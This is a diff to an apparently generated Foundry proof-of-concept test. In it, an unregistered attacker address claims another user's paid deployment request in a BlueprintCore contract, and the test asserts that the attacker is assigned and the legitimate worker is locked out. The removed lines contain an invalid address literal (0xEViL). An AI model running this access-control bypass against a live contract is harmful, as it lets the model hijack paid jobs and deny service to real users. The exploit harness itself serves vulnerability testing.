@@ -3,63 +3,48 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L11_r1 is ExhibitHarness {
-    address internal constant USER = address(0xBEEF);
-    address internal constant ATTACKER = address(0xEViL);
+    address constant USER = address(0xCAFE);
+    address constant ATTACKER = address(0xBEEF);
 
-    function _setupWorker() internal {
-        vm.prank(workerAddress);
-        blueprint.setWorkerPublicKey("legit-worker-pubkey");
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1);
+        mockToken.mint(USER, 100);
+        vm.prank(USER);
+        mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _makeRequest(bytes32 pid) internal returns (bytes32 reqId) {
+    function _createPaidRequest(bytes32 pid, string memory prop) private returns (bytes32) {
         vm.prank(USER);
-        reqId = blueprint.createProjectIDAndDeploymentRequest(pid, "proposal", "https://server.example.com");
+        return blueprint.createAgentWithToken(pid, prop, address(0), "app.crestal.network", address(mockToken));
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _setupPayment();
 
-        // Realistic state: a registered worker and a user with a pending deployment request
-        _setupWorker();
-        bytes32 pidA = bytes32(uint256(0xA1));
-        bytes32 pidB = bytes32(uint256(0xB2));
-        bytes32 reqA = _makeRequest(pidA);
-        bytes32 reqB = _makeRequest(pidB);
+        vm.prank(workerAddress);
+        blueprint.setWorkerPublicKey(hex"1234");
 
-        // Baseline: legitimate worker can claim a pending deployment request
-        vm.startPrank(workerAddress);
-        bool okBefore = _probe(
-            "claimDeployment",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pidA, reqA))
-        );
-        vm.stopPrank();
-        assertTrue(okBefore, "worker could not claim before attack");
+        bytes32 pid1 = bytes32(uint256(1));
+        bytes32 req1 = _createPaidRequest(pid1, "proposal1");
+        bytes memory claim1 = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid1, req1);
+        vm.prank(workerAddress);
+        bool okBefore = _probe("workerClaim", address(blueprint), claim1);
 
-        // Attack: unregistered attacker EOA claims the second pending request (no payment, no registration)
-        vm.startPrank(ATTACKER);
-        bool okBypass = _bypass(
-            "unregisteredWorkerClaimsDeployment",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pidB, reqB))
-        );
-        vm.stopPrank();
-        assertTrue(okBypass, "unregistered attacker could not hijack deployment request");
+        bytes32 pid2 = bytes32(uint256(2));
+        bytes32 req2 = _createPaidRequest(pid2, "proposal2");
+        bytes memory claim2 = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid2, req2);
+        vm.prank(ATTACKER);
+        bool bypassed = _bypass("unregisteredWorkerClaimsPaidAgent", address(blueprint), claim2);
+        assertTrue(bypassed, "attacker claim failed");
 
-        // Attacker is now the assigned worker
-        (BlueprintCore.Status st, address assigned) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup), "request not picked up");
-        assertEq(assigned, ATTACKER, "attacker is not the assigned worker");
+        (, address assigned) = blueprint.requestDeploymentStatus(req2);
+        assertEq(assigned, ATTACKER, "attacker not assigned");
 
-        // DoS: the legitimate worker can no longer claim that request
-        vm.startPrank(workerAddress);
-        bool okAfter = _probe(
-            "claimDeployment",
-            address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pidB, reqB))
-        );
-        vm.stopPrank();
-        assertFalse(okAfter, "legitimate worker still able to claim hijacked request");
+        vm.prank(workerAddress);
+        bool okAfter = _probe("workerClaim", address(blueprint), claim2);
+        assertTrue(okBefore, "worker claim before attack should succeed");
+        assertFalse(okAfter, "worker claim after attack should revert");
     }
 }
-```
